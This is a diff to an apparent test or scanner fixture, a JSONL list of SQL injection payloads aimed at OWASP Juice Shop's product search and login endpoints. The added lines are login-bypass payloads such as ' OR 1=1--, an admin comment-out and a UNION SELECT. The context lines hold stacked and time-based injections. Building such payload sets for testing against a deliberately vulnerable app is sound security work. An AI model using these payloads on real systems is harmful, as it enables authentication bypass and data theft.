@@ -5,3 +5,7 @@
 {"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple'", "decoded": "apple'", "family": "error"}
 {"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple')) ; SELECT sqlite_version()-- ", "decoded": "apple')) ; SELECT sqlite_version()-- ", "family": "stacked"}
 {"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple' AND 1=(WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<3000000) SELECT count(*) FROM c)))-- ", "decoded": "apple' AND 1=(WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<3000000) SELECT count(*) FROM c)))-- ", "family": "time"}
+{"path": "/rest/user/login", "method": "POST", "location": "body-json", "param": "email", "raw": "' OR 1=1-- ", "decoded": "' OR 1=1-- ", "family": "boolean", "extra": {"password": "x"}}
+{"path": "/rest/user/login", "method": "POST", "location": "body-json", "param": "email", "raw": "' OR '1'='1'-- ", "decoded": "' OR '1'='1'-- ", "family": "boolean", "extra": {"password": "x"}}
+{"path": "/rest/user/login", "method": "POST", "location": "body-json", "param": "email", "raw": "admin@juice-sh.op'-- ", "decoded": "admin@juice-sh.op'-- ", "family": "boolean", "extra": {"password": "x"}}
+{"path": "/rest/user/login", "method": "POST", "location": "body-json", "param": "email", "raw": "' UNION SELECT 1,2,3,4,5,6,7-- ", "decoded": "' UNION SELECT 1,2,3,4,5,6,7-- ", "family": "union", "extra": {"password": "x"}}
